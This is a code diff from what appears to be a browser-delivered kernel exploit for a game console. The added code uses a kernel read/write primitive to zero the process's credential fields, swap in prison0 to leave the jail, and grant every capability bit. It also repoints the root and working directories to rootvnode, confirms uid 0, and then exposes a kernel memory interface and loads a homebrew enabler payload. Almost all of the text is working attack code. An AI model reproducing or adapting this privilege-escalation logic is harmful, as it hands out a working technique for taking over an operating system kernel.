-  iface.defused = teardown(k, kbase, ofs, shot.devs, shot.queues, hostFree);
-  say(iface.defused
-      ? "handles defused -- this page may close"
-      : "the handles are NOT defused -- do not let this page close");
+    const ucred = proc && k.read_v(plus(proc, 0x40));
+    if (!ucred || !inHeap(ucred)) { return failOut("[9] no credentials"); }
 
-  const want = (ctx.params && ctx.params.get("payload"));
-  const mode = (ctx.params && ctx.params.get("mode")) || "";
-  if (want !== "") {
-    iface.payload = (mode === "goldhen")
-      ? await loadEnabler(want || "goldhen.bin", k, kbase, hostFree)
-      : await loadPayload(want || "hen.bin");
+    const z4 = new Uint8Array([0, 0, 0, 0]);
+    const offs = [0x04, 0x08, 0x0c, 0x14];
+    for (let i = 0; i < offs.length; i++) k.write(plus(ucred, offs[i]), z4);
+    k.write(plus(ucred, 0x10), new Uint8Array([1, 0, 0, 0]));
+
+    const prison0 = k.read_v(kat(K.prison0));
+    if (!prison0 || !inText(prison0)) {
+      return failOut(
+        "[9] prison0 pointer is " + (prison0 ? text(prison0) : "unreadable")
+          + " -- not touching credentials",
+      );
+    }
+    k.write_v(plus(ucred, 0x30), prison0);
+    const caps = new Uint8Array(16); caps.fill(0xff);
+    k.write(plus(ucred, 0x60), caps);
+
+    const rootvnode = k.read_v(kat(K.rootvnode));
+    if (!rootvnode || !inHeap(rootvnode)) { return failOut("[9] rootvnode is not set"); }
+    k.write_v(plus(fdt, 0x10), rootvnode);
+    k.write_v(plus(fdt, 0x18), rootvnode);
+
+    if (sc(S.getuid).i32 !== 0) { return failOut("[9] still not root"); }
+    say("[9] jailbroken, uid 0");
+
+    const iface = {
+      base: kbase,
+      curproc: proc,
+      curproc_fd: fdt,
+      curproc_ofiles: ofs,
+      thread: thread,
+      read: function (at, len) {
+        const out = new Uint8Array(len);
+        let got = 0;
+        while (got < len) {
+          const n = Math.min(len - got, STAGE_MAX);
+          const s = k.read(plus(at, got), n);
+          if (!s) return null;
+          out.set(s, got); got += n;
+        }
+        return out;
+      },
+      write: function (at, bytes) {
+        let done2 = 0;
+        while (done2 < bytes.length) {
+          const n = Math.min(bytes.length - done2, STAGE_MAX);
+          if (!k.write(plus(at, done2), bytes.subarray(done2, done2 + n))) return false;
+          done2 += n;
+        }
+        return true;
+      },
+      read8: function (at) { return k.read_v(at); },
+      write8: function (at, q) { return k.write_v(at, q); },
+      data_base: kbase,
+    };
+
+    iface.devs = shot.devs;
+    iface.queues = shot.queues;
+    if (ctx.state) ctx.state.afterglow = iface;
+
+    say("[10] kernel interface is live -- " + shot.devs.length + " handles held open");
+
+    iface.defused = teardown(k, kbase, ofs, shot.devs, shot.queues, hostFree);
+    say(iface.defused
+        ? "handles defused -- this page may close"
+        : "the handles are NOT defused -- do not let this page close");
+
+    const want = (ctx.params && ctx.params.get("payload"));
+    const mode = (ctx.params && ctx.params.get("mode")) || "";
+    if (want !== "") {
+      iface.payload = (mode === "goldhen")
+        ? await loadEnabler(want || "goldhen.bin", k, kbase, hostFree)
+        : await loadPayload(want || "hen.bin");
+    }
+    say("done -- jailbroken, rwx open, syscall 11 is a kexec gate"
+        + (iface.payload ? ", enabler running" : ""));
+    return iface;
+  } finally {
+    shot.closeQueuedDevs();
   }
-  say("done -- jailbroken, rwx open, syscall 11 is a kexec gate"
-      + (iface.payload ? ", enabler running" : ""));
-  return iface;
 }
 
 export async function runAfterglow(ctx, opts) {
